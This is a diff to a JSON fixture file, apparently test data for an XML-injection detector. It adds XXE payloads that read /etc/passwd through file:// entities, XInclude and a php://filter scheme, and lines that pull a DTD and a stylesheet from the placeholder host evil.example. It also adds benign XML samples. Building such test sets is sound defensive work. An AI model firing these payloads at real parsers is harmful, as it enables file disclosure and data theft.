@@ -31,6 +31,10 @@
    [
     "q",
     "xmlns:xi\n\f= \r'http://www.w3.org/2001/xinclude1"
+   ],
+   [
+    "_raw",
+    "<x:include xmlns:x=\"http://www.w3.org/2001/XInclude\" href=\"/etc/passwd\" parse=\"text\"/>"
    ]
   ],
   "xxe.xslt": [
@@ -81,6 +85,32 @@
    [
     "q",
     "<xsl:copy-of select=\"document('/etc/passwd')\"/>"
+   ]
+  ],
+  "xxe.ext_dtd": [
+   [
+    "_raw",
+    "<!DOCTYPE foo SYSTEM \"http://evil.example/x.dtd\"><foo/>"
+   ],
+   [
+    "_raw",
+    "<!DOCTYPE foo PUBLIC \"x\" \"file:///etc/passwd\"><foo/>"
+   ]
+  ],
+  "xxe.entity_scheme": [
+   [
+    "q",
+    "<!ENTITY % xxe SYSTEM \"php://filter/convert.base64-encode/resource=/etc/passwd\">"
+   ],
+   [
+    "_raw",
+    "<!DOCTYPE foo [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]>"
+   ]
+  ],
+  "xxe.xml_stylesheet": [
+   [
+    "_raw",
+    "<?xml-stylesheet type=\"text/xsl\" href=\"http://evil.example/x.xsl\"?><x/>"
    ]
   ]
  },
@@ -143,6 +173,14 @@
   [
    "q",
    "<test></test>"
+  ],
+  [
+   "_raw",
+   "<!DOCTYPE html PUBLIC \"-//W3C//DTD XHTML 1.0 Strict//EN\" \"http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd\"><html></html>"
+  ],
+  [
+   "_raw",
+   "<?xml-stylesheet type=\"text/xsl\" href=\"/feed.xsl\"?><rss/>"
   ]
  ]
 }
